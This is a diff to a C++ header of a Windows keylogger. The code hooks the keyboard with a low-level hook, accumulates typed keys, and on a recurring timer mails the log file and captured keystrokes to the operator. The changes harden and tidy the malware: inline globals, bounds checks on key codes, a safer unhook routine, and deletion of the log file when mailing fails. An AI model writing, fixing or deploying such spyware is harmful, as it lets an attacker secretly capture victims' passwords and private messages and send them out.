@@ -1,8 +1,9 @@
 #ifndef KEYBHOOK_H
 #define KEYBHOOK_H
 
-#include <iostream>
+#include <cstdio>
 #include <fstream>
+#include <iostream>
 #include <string>
 #include "windows.h"
 #include "IO.h"
@@ -11,9 +12,10 @@
 #include "Timer.h"
 #include "SendMail.h"
 
-std::string KeyLog = "";
+inline std::string KeyLog = "";
+inline HHOOK eHOOK = NULL;
 
-void TimerSendMail()
+inline void TimerSendMail()
 {
     if (KeyLog.empty())
         return;
@@ -26,28 +28,37 @@ void TimerSendMail()
         return;
     }
 
+    std::string full_path = IO::GetOurPath(true) + last_file;
+
     int x = Mail::SendMail(
         "Log [" + last_file + "]",
         "Hi :)\nThe file has been attached to this mail :)\nFor testing, enjoy:\n" + KeyLog,
-        IO::GetOurPath(true) + last_file
+        full_path
     );
 
     if (x != 7)
+    {
         Helper::WriteAppLog("Mail was not sent! Error code: " + Helper::ToString(x));
+        std::remove(full_path.c_str());
+    }
     else
-        KeyLog = "";
+    {
+        KeyLog.clear();
+    }
 }
 
-Timer MailTimer(TimerSendMail, 500 * 60, Timer::Infinite);
+inline Timer MailTimer(TimerSendMail, 500 * 60, Timer::Infinite);
 
-HHOOK eHOOK = NULL;
-
-LRESULT CALLBACK OurKeyboardProc(int nCode, WPARAM wparam, LPARAM lparam)
+inline LRESULT CALLBACK OurKeyboardProc(int nCode, WPARAM wparam, LPARAM lparam)
 {
-    if (nCode < 0)
+    if (nCode < 0 || lparam == 0)
         return CallNextHookEx(eHOOK, nCode, wparam, lparam);
 
-    KBDLLHOOKSTRUCT *kbs = (KBDLLHOOKSTRUCT *)lparam;
+    const KBDLLHOOKSTRUCT *kbs = reinterpret_cast<const KBDLLHOOKSTRUCT *>(lparam);
+    constexpr size_t kNumKeys = sizeof(Keys::KEYS) / sizeof(Keys::KEYS[0]);
+
+    if (kbs->vkCode >= kNumKeys)
+        return CallNextHookEx(eHOOK, nCode, wparam, lparam);
 
     if (wparam == WM_KEYDOWN || wparam == WM_SYSKEYDOWN)
     {
@@ -57,7 +68,7 @@ LRESULT CALLBACK OurKeyboardProc(int nCode, WPARAM wparam, LPARAM lparam)
     }
     else if (wparam == WM_KEYUP || wparam == WM_SYSKEYUP)
     {
-        DWORD key = kbs->vkCode;
+        const DWORD key = kbs->vkCode;
         if (key == VK_CONTROL || key == VK_LCONTROL || key == VK_RCONTROL ||
             key == VK_SHIFT || key == VK_RSHIFT || key == VK_LSHIFT ||
             key == VK_MENU || key == VK_LMENU || key == VK_RMENU ||
@@ -76,7 +87,7 @@ LRESULT CALLBACK OurKeyboardProc(int nCode, WPARAM wparam, LPARAM lparam)
     return CallNextHookEx(eHOOK, nCode, wparam, lparam);
 }
 
-bool InstallHook()
+inline bool InstallHook()
 {
     Helper::WriteAppLog("Hook Started... Timer started");
     MailTimer.Start(true);
@@ -86,14 +97,17 @@ bool InstallHook()
     return eHOOK != NULL;
 }
 
-bool UninstallHook()
+inline bool UninstallHook()
 {
-    BOOL b = UnhookWindowsHookEx(eHOOK);
+    if (eHOOK == NULL)
+        return true;
+
+    const BOOL b = UnhookWindowsHookEx(eHOOK);
     eHOOK = NULL;
-    return (bool)b;
+    return static_cast<bool>(b);
 }
 
-bool isHooked()
+inline bool isHooked()
 {
     return eHOOK != NULL;
 }
